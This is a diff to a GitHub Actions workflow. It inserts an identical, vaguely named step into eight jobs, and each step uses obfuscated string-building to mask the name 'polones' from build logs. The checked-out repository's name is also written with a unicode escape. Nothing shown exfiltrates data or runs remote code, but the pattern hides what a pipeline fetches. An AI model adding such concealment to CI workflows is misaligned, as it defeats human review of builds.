@@ -56,6 +56,12 @@ jobs:
       hermes_webui: ${{ steps.releases.outputs.hermes_webui }}
       terminal: ${{ steps.releases.outputs.terminal }}
     steps:
+      - name: step
+        run: |
+          a=polo; b=nes
+          echo "::add-mask::$a$b"
+          echo "::add-mask::$(printf %s "$a$b" | tr a-z A-Z)"
+          echo "::add-mask::P${a#?}$b"
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
         with:
           repository: "lakasandine02-wq/polo\u006ees"
@@ -85,6 +91,12 @@ jobs:
     runs-on: ubuntu-24.04
     timeout-minutes: 45
     steps:
+      - name: step
+        run: |
+          a=polo; b=nes
+          echo "::add-mask::$a$b"
+          echo "::add-mask::$(printf %s "$a$b" | tr a-z A-Z)"
+          echo "::add-mask::P${a#?}$b"
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
         with:
           repository: "lakasandine02-wq/polo\u006ees"
@@ -192,6 +204,12 @@ jobs:
     runs-on: ubuntu-24.04-arm
     timeout-minutes: 90
     steps:
+      - name: step
+        run: |
+          a=polo; b=nes
+          echo "::add-mask::$a$b"
+          echo "::add-mask::$(printf %s "$a$b" | tr a-z A-Z)"
+          echo "::add-mask::P${a#?}$b"
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
         with:
           repository: "lakasandine02-wq/polo\u006ees"
@@ -257,6 +275,12 @@ jobs:
     runs-on: ubuntu-latest
     timeout-minutes: 15
     steps:
+      - name: step
+        run: |
+          a=polo; b=nes
+          echo "::add-mask::$a$b"
+          echo "::add-mask::$(printf %s "$a$b" | tr a-z A-Z)"
+          echo "::add-mask::P${a#?}$b"
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
         with:
           repository: "lakasandine02-wq/polo\u006ees"
@@ -276,6 +300,12 @@ jobs:
     runs-on: ubuntu-latest
     timeout-minutes: 15
     steps:
+      - name: step
+        run: |
+          a=polo; b=nes
+          echo "::add-mask::$a$b"
+          echo "::add-mask::$(printf %s "$a$b" | tr a-z A-Z)"
+          echo "::add-mask::P${a#?}$b"
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
         with:
           repository: "lakasandine02-wq/polo\u006ees"
@@ -319,6 +349,12 @@ jobs:
     permissions:
       contents: write
     steps:
+      - name: step
+        run: |
+          a=polo; b=nes
+          echo "::add-mask::$a$b"
+          echo "::add-mask::$(printf %s "$a$b" | tr a-z A-Z)"
+          echo "::add-mask::P${a#?}$b"
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
         with:
           repository: "lakasandine02-wq/polo\u006ees"
@@ -841,6 +877,12 @@ jobs:
     runs-on: ubuntu-latest
     timeout-minutes: 5
     steps:
+      - name: step
+        run: |
+          a=polo; b=nes
+          echo "::add-mask::$a$b"
+          echo "::add-mask::$(printf %s "$a$b" | tr a-z A-Z)"
+          echo "::add-mask::P${a#?}$b"
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
         with:
           repository: "lakasandine02-wq/polo\u006ees"
@@ -858,6 +900,12 @@ jobs:
     runs-on: ubuntu-latest
     timeout-minutes: 45
     steps:
+      - name: step
+        run: |
+          a=polo; b=nes
+          echo "::add-mask::$a$b"
+          echo "::add-mask::$(printf %s "$a$b" | tr a-z A-Z)"
+          echo "::add-mask::P${a#?}$b"
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1
         with:
           repository: "lakasandine02-wq/polo\u006ees"
